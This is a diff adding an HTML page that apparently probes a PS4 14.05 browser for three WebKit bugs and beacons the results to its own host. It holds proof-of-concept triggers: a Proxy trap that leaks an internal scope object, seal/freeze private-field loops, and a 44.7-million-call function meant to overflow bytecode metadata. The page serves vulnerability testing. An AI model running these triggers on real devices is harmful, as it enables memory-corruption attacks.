@@ -1,0 +1,338 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,user-scalable=no">
+<title>PS4 14.05 WebKit fix probe</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{background:#0a0a0c;color:#d8dde6;font:15px/1.5 system-ui,-apple-system,"Segoe UI",sans-serif;padding:18px 12px}
+main{width:min(680px,100%);margin:0 auto}
+h1{font-size:18px;letter-spacing:.12em;color:#e8c15a;text-align:center}
+.sub{text-align:center;color:#7d8794;font-size:12px;margin:4px 0 12px}
+.warn{margin:0 0 16px;padding:10px 12px;border-radius:8px;background:#2a1a12;border:1px solid #4a3016;color:#e8b36a;font-size:12px}
+.card{background:#121317;border:1px solid #23262c;border-radius:10px;padding:14px;margin-bottom:12px}
+.card h2{font-size:14px;color:#e8c15a;letter-spacing:.04em}
+.card .ref{color:#7d8794;font-size:11px;margin:2px 0 8px}
+.card p{color:#9aa4b2;font-size:12px;margin-bottom:10px}
+button{background:#1a2230;color:#d8dde6;border:1px solid #324055;border-radius:8px;
+       padding:12px 14px;font:600 13px/1 inherit;min-height:44px;cursor:pointer;width:100%;margin-top:6px}
+button:hover{border-color:#e8c15a}
+button.danger{background:#2a1214;border-color:#5a2026;color:#ff8a80}
+.badge{display:inline-block;padding:2px 8px;border-radius:99px;font-size:11px;font-weight:700;letter-spacing:.05em}
+.b-unv{background:#3a2f12;color:#e8c15a}
+.b-fix{background:#12351f;color:#58d68d}
+.b-bad{background:#3a1512;color:#ff6b5e}
+.b-err{background:#2a2a2a;color:#b9c2cf}
+pre{white-space:pre-wrap;word-break:break-word;background:#0b0c10;border:1px solid #1d2026;border-radius:8px;
+    padding:10px;font:11px/1.45 Consolas,"Courier New",monospace;color:#c8d0da;margin-top:10px;max-height:260px;overflow:auto}
+.note{margin-top:14px;color:#7d8794;font-size:11px}
+.ok{color:#58d68d}.bad{color:#ff6b5e}.dim{color:#8d97a5}
+</style>
+</head>
+<body>
+<main>
+  <h1>WEBKIT FIX PROBE</h1>
+  <div class="sub">PS4 14.05 &middot; three WebKit regression tests</div>
+  <div class="sub" id="fw">detecting browser&hellip;</div>
+
+  <div class="warn">
+    <b>Unverified.</b> Nothing on this page has been run on a PS4 yet. The page only
+    tells you what the console answers. A result is evidence, not proof:
+    "no crash" does not always mean "fixed".
+  </div>
+
+  <div class="card">
+    <h2>1. JSScope leak &mdash; bug 267425</h2>
+    <div class="ref">rdar 120777816 &middot; commit ceb7e89 &middot; fixed in 14.05 source</div>
+    <p>A Proxy <code>get</code>/<code>set</code> trap must not see the internal
+       scope object as <code>this</code>. The test checks that the trap receives
+       <code>undefined</code>. An object answer means the leak is still open.</p>
+    <div id="s1"><span class="badge b-unv">NOT RUN</span></div>
+    <button onclick="run267425()">Run JSScope leak test (20,000 loops)</button>
+    <pre id="l1">waiting</pre>
+  </div>
+
+  <div class="card">
+    <h2>2. Private fields seal/freeze &mdash; CVE-2026-20608</h2>
+    <div class="ref">commit 672cdd3 &middot; fixed in 14.05 source</div>
+    <p>Seal and freeze an object that holds a private <code>#field</code>, then
+       write the field, 10,000 times each. A vulnerable build can crash or act
+       on a stale shape. A clean run only means "no crash seen".</p>
+    <div id="s2"><span class="badge b-unv">NOT RUN</span></div>
+    <button onclick="run20608()">Run seal/freeze test (20,000 loops)</button>
+    <pre id="l2">waiting</pre>
+  </div>
+
+  <div class="card">
+    <h2>3. Bytecode metadata overflow &mdash; CVE-2026-64784</h2>
+    <div class="ref">bug 317632 &middot; commit 97df94e &middot; fixed in 14.05 source</div>
+    <p>The real test makes one function with about 44.7 million <code>call</code>
+       opcodes. That needs about 4.29 GB of metadata. On an unfixed build the
+       buffer size wraps and the write runs far past the buffer. On a fixed
+       build you get a <code>RangeError</code>.</p>
+    <p><b class="bad">This test can close or crash the browser.</b> The small
+       check below is safe. It cannot prove the fix; only the full test can.</p>
+    <div id="s3"><span class="badge b-unv">NOT RUN</span></div>
+    <button onclick="runSmall64784()">Safe check (200,000 calls)</button>
+    <button class="danger" onclick="runFull64784()">Run the full test (needs ~4.29 GB)</button>
+    <pre id="l3">waiting</pre>
+  </div>
+
+  <div class="note">
+    Results are sent to the host and saved in <code>logs/t.log</code>.
+    A browser crash sends nothing, so check the host console too.
+  </div>
+</main>
+
+<script>
+(function () {
+  var ua = navigator.userAgent;
+  var m = ua.match(/PlayStation 4\/([\d.]+)/);
+  var fwEl = document.getElementById("fw");
+  if (m) {
+    fwEl.innerHTML = "console: PS4 <b>" + m[1] + "</b>" + (m[1] === "14.05" ? "" : " &mdash; probe is written for 14.05");
+  } else {
+    fwEl.innerHTML = "not a PS4 &mdash; results here do not describe a console";
+  }
+})();
+
+function log(id, text) {
+  var el = document.getElementById(id);
+  el.textContent += "\n" + text;
+  el.scrollTop = el.scrollHeight;
+}
+function setStatus(id, cls, text) {
+  document.getElementById(id).innerHTML = '<span class="badge ' + cls + '">' + text + "</span>";
+}
+function send(text) {
+  try {
+    var body = "probe " + text;
+    if (navigator.sendBeacon) navigator.sendBeacon("/t", body);
+    else { var x = new XMLHttpRequest(); x.open("POST", "/t", false); x.send(body); }
+  } catch (e) {}
+}
+function uaTag() {
+  var m = navigator.userAgent.match(/PlayStation 4\/([\d.]+)/);
+  return m ? "fw=" + m[1] : "desktop";
+}
+
+/* ---- Test 1: bug 267425, JSScope must not reach the Proxy trap ---- */
+var leakGetById = function () {
+  class Leaker { leak() { return super.foo; } }
+  Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, receiver) { return receiver; } });
+  var leak = Leaker.prototype.leak;
+  return (function () { return leak(); })();
+};
+var leakGetByVal = function () {
+  class Leaker { leak() { return super[Math.random() < 0.5 ? "foo" : "bar"]; } }
+  Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, receiver) { return receiver; } });
+  var leak = Leaker.prototype.leak;
+  return (function () { return leak(); })();
+};
+var leakSetById = function () {
+  var seen;
+  class Leaker { leak() { super.foo = {}; return seen; } }
+  Leaker.prototype.__proto__ = new Proxy({}, { set: function (t, p, v, receiver) { seen = receiver; return true; } });
+  var leak = Leaker.prototype.leak;
+  return (function () { return leak(); })();
+};
+var leakSetByVal = function () {
+  var seen;
+  class Leaker { leak() { super[Math.random() < 0.5 ? "foo" : "bar"] = {}; return seen; } }
+  Leaker.prototype.__proto__ = new Proxy({}, { set: function (t, p, v, receiver) { seen = receiver; return true; } });
+  var leak = Leaker.prototype.leak;
+  return (function () { return leak(); })();
+};
+
+function run267425() {
+  var logId = "l1", statusId = "s1", total = 20000, done = 0, leaks = 0, errors = 0;
+  document.getElementById(logId).textContent = "start, " + total + " loops";
+  setStatus(statusId, "b-unv", "RUNNING");
+  var tests = [["get_by_id", leakGetById], ["get_by_val", leakGetByVal],
+               ["set_by_id", leakSetById], ["set_by_val", leakSetByVal]];
+  var t0 = Date.now();
+
+  function chunk() {
+    try {
+      for (var i = 0; i < 500 && done < total; i++, done++) {
+        for (var k = 0; k < tests.length; k++) {
+          var r = tests[k][1]();
+          if (r !== undefined && r !== null) {
+            leaks++;
+            if (leaks <= 3) log(logId, "leak via " + tests[k][0] + ": receiver is typeof " + typeof r +
+              (typeof r === "object" ? " (" + Object.prototype.toString.call(r) + ")" : ""));
+          }
+        }
+      }
+    } catch (e) {
+      errors++;
+      if (errors <= 3) log(logId, "error: " + e);
+    }
+    if (done < total) { setTimeout(chunk, 0); return; }
+    var ms = Date.now() - t0;
+    if (leaks > 0) {
+      setStatus(statusId, "b-bad", "LEAK OPEN");
+      log(logId, "result: LEAK OPEN - " + leaks + " object receivers in " + done + " loops, " + ms + " ms");
+      send("bug267425 LEAK_OPEN loops=" + done + " leaks=" + leaks + " ms=" + ms + " " + uaTag());
+    } else if (errors > 0) {
+      setStatus(statusId, "b-err", "ERROR");
+      log(logId, "result: ERROR - the test threw, verdict unknown");
+      send("bug267425 ERROR loops=" + done + " " + uaTag());
+    } else {
+      setStatus(statusId, "b-fix", "NO LEAK");
+      log(logId, "result: NO LEAK - receiver was undefined in " + done + " loops, " + ms + " ms");
+      send("bug267425 NO_LEAK loops=" + done + " ms=" + ms + " " + uaTag());
+    }
+  }
+  setTimeout(chunk, 0);
+}
+
+/* ---- Test 2: CVE-2026-20608, private field attributes on seal/freeze ---- */
+function run20608() {
+  var logId = "l2", statusId = "s2";
+  document.getElementById(logId).textContent = "start, 10,000 seal + 10,000 freeze";
+  setStatus(statusId, "b-unv", "RUNNING");
+  var hasPrivate = true;
+  try { new Function("class C { #f; m(){ this.#f = 1; } }; new C();"); }
+  catch (e) { hasPrivate = false; }
+  if (!hasPrivate) {
+    setStatus(statusId, "b-err", "NO PRIVATE FIELDS");
+    log(logId, "this engine has no private class fields, so the test cannot run");
+    send("cve2026_20608 SKIP no_private_fields " + uaTag());
+    return;
+  }
+  var t0 = Date.now();
+  try {
+    class C { #field; setField(v) { this.#field = v; } }
+    var i;
+    for (i = 0; i < 10000; i++) { var c = new C(); Object.seal(c); c.setField(i); }
+    log(logId, "seal loop done at " + (Date.now() - t0) + " ms, page alive");
+    for (i = 0; i < 10000; i++) { var d = new C(); Object.freeze(d); d.setField(i); }
+    var ms = Date.now() - t0;
+    var check = new C(); Object.freeze(check);
+    var threw = false;
+    try { check.setField(7); } catch (e) { threw = true; }
+    setStatus(statusId, "b-fix", "NO CRASH");
+    log(logId, "result: NO CRASH - 20,000 loops in " + ms + " ms; field write after freeze " +
+      (threw ? "threw" : "was allowed"));
+    send("cve2026_20608 NO_CRASH loops=20000 ms=" + ms + " frozen_write=" + (threw ? "throw" : "ok") + " " + uaTag());
+  } catch (e) {
+    setStatus(statusId, "b-err", "ERROR");
+    log(logId, "result: ERROR - " + e + " (not a crash, verdict unknown)");
+    send("cve2026_20608 ERROR " + uaTag());
+  }
+}
+
+/* ---- Test 3: CVE-2026-64784, metadata offset overflow ---- */
+function runSmall64784() {
+  var logId = "l3", statusId = "s3";
+  setStatus(statusId, "b-unv", "SAFE CHECK");
+  document.getElementById(logId).textContent = "safe check, 200,000 calls";
+  var t0 = Date.now();
+  try {
+    var n = 200000;
+    var src = "a();".repeat(n);
+    var f = new Function("a", src);
+    f(function () {});
+    var ms = Date.now() - t0;
+    setStatus(statusId, "b-unv", "UNVERIFIED");
+    log(logId, "ran " + n + " calls in " + ms + " ms, no error");
+    log(logId, "this says nothing about the fix: the overflow needs about 4.29 GB");
+    send("cve2026_64784 SMALL_OK calls=" + n + " ms=" + ms + " " + uaTag());
+  } catch (e) {
+    setStatus(statusId, "b-unv", "UNVERIFIED");
+    log(logId, "small check threw: " + e + " (not the regression test)");
+    send("cve2026_64784 SMALL_ERROR " + uaTag());
+  }
+}
+
+function runFull64784() {
+  var logId = "l3", statusId = "s3";
+  var ok = confirm("Full test: one function with 44,739,242 call opcodes.\n\n" +
+    "It needs about 4.29 GB of metadata. The browser will use all free memory.\n" +
+    "A fixed build throws RangeError. An unfixed build may crash the page.\n" +
+    "The test runs in a worker, so this page should stay alive.\n\n" +
+    "Run it?");
+  if (!ok) return;
+  setStatus(statusId, "b-unv", "RUNNING");
+  document.getElementById(logId).textContent = "full test starts in a worker, so this page stays alive";
+  send("cve2026_64784 FULL_START worker=1 " + uaTag());
+
+  // The big allocation runs in a worker. If the console kills it for memory,
+  // the page survives and can still report that.
+  var wsrc = [
+    'setInterval(function () { self.postMessage({t:"hb"}); }, 2000);',
+    'try {',
+    '  var t0 = Date.now();',
+    '  var f = new Function("a", "a();".repeat(44739242));',
+    '  self.postMessage({t:"built", ms:Date.now()-t0});',
+    '  var t1 = Date.now();',
+    '  try { f(function () {}); self.postMessage({t:"no_error", ms:Date.now()-t1}); }',
+    '  catch (e) { self.postMessage({t:"call_error", name:String(e.name), msg:String(e.message), ms:Date.now()-t1}); }',
+    '} catch (e) { self.postMessage({t:"build_error", name:String(e.name), msg:String(e.message)}); }'
+  ].join("\n");
+
+  var w, t0 = Date.now(), last = Date.now(), done = false;
+  function finish(badge, cls, text, beacon) {
+    if (done) return;
+    done = true;
+    clearInterval(watch);
+    setStatus(statusId, cls, badge);
+    log(logId, text);
+    send(beacon + " " + uaTag());
+  }
+  var watch = setInterval(function () {
+    if (done) return;
+    if (Date.now() - last > 10000) {
+      finish("WORKER SILENT", "b-err",
+        "no message from the worker for 10 s. The browser killed it for memory. This page is still alive.",
+        "cve2026_64784 WORKER_SILENT");
+    }
+  }, 1000);
+
+  try {
+    w = new Worker(URL.createObjectURL(new Blob([wsrc], {type: "text/javascript"})));
+  } catch (e) {
+    finish("NO WORKER", "b-err", "this browser cannot start a worker: " + e, "cve2026_64784 NO_WORKER");
+    return;
+  }
+  w.onerror = function (e) {
+    finish("WORKER ERROR", "b-err", "worker error: " + (e.message || "unknown"), "cve2026_64784 WORKER_ERROR");
+  };
+  w.onmessage = function (ev) {
+    var d = ev.data || {};
+    last = Date.now();
+    if (d.t === "hb") return;
+    if (d.t === "built") {
+      log(logId, "function built at " + d.ms + " ms, now calling it");
+      return;
+    }
+    if (d.t === "call_error") {
+      if (d.name === "RangeError") {
+        finish("RANGE ERROR", "b-fix",
+          "result: RangeError after " + d.ms + " ms. The overflow was caught, so the 14.05 fix looks present. Message: " + d.msg,
+          "cve2026_64784 RANGE_ERROR msg=" + encodeURIComponent(d.msg) + " ms=" + d.ms);
+      } else {
+        finish("MEMORY ERROR", "b-err",
+          "result: error, not a RangeError: " + d.name + ": " + d.msg,
+          "cve2026_64784 MEMORY_ERROR name=" + encodeURIComponent(d.name) + " msg=" + encodeURIComponent(d.msg));
+      }
+      return;
+    }
+    if (d.t === "build_error") {
+      finish("BUILD FAILED", "b-err",
+        "the function did not build: " + d.name + ": " + d.msg,
+        "cve2026_64784 BUILD_FAILED name=" + encodeURIComponent(d.name) + " msg=" + encodeURIComponent(d.msg));
+      return;
+    }
+    if (d.t === "no_error") {
+      finish("NO ERROR", "b-bad",
+        "result: NO ERROR - 44.7M calls ran in " + d.ms + " ms. On a fixed build this is unexpected.",
+        "cve2026_64784 NO_ERROR loops=44739242");
+    }
+  };
+}
+</script>
+</body>
+</html>
